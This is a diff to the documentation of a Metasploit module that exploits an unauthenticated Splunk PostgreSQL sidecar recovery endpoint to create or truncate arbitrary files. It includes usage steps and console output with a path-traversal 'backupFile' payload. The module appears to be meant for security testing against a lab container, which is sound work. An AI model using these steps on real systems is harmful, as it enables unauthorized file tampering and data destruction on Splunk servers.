@@ -35,7 +35,7 @@ Wait for `http://127.0.0.1:8000/en-US/account/login` to answer and for the
 2. `use auxiliary/admin/http/splunk_postgres_sidecar_file_write`
 3. `set RHOSTS <target>` and `set RPORT 8000`
 4. `set FILEPATH /tmp/msf-splunk-created`
-5. `check` - reports `The target appears to be vulnerable. The PostgreSQL sidecar recovery endpoint is reachable without authentication (HTTP 400)`
+5. `check` - reports `The target appears to be vulnerable. Splunk detected and the PostgreSQL sidecar recovery endpoint is reachable without authentication (HTTP 400)`
 6. `run` - reports `Recovery backup queued (...)`, and `/tmp/msf-splunk-created` exists inside the container afterwards.
 7. For truncation: create a file with content on the target, `set FILEPATH <that file>`, `set ACTION TRUNCATE`, `run`.
 
@@ -67,7 +67,7 @@ operator's intent and is reported in the output and notes.
 
 ```
 msf auxiliary(admin/http/splunk_postgres_sidecar_file_write) > check
-[+] 127.0.0.1:8000 - The target appears to be vulnerable. The PostgreSQL sidecar recovery endpoint is reachable without authentication (HTTP 400)
+[+] 127.0.0.1:8000 - The target appears to be vulnerable. Splunk detected and the PostgreSQL sidecar recovery endpoint is reachable without authentication (HTTP 400)
 msf auxiliary(admin/http/splunk_postgres_sidecar_file_write) > run
 [*] CREATE /tmp/msf-splunk-created as the splunk service account (backupFile: ../../../../../../../../../tmp/msf-splunk-created)
 [*] Recovery backup queued (id b76b20f6-4efc-4d30-9ed6-a059bf3f8676, state BackupPending); verify /tmp/msf-splunk-created on the target
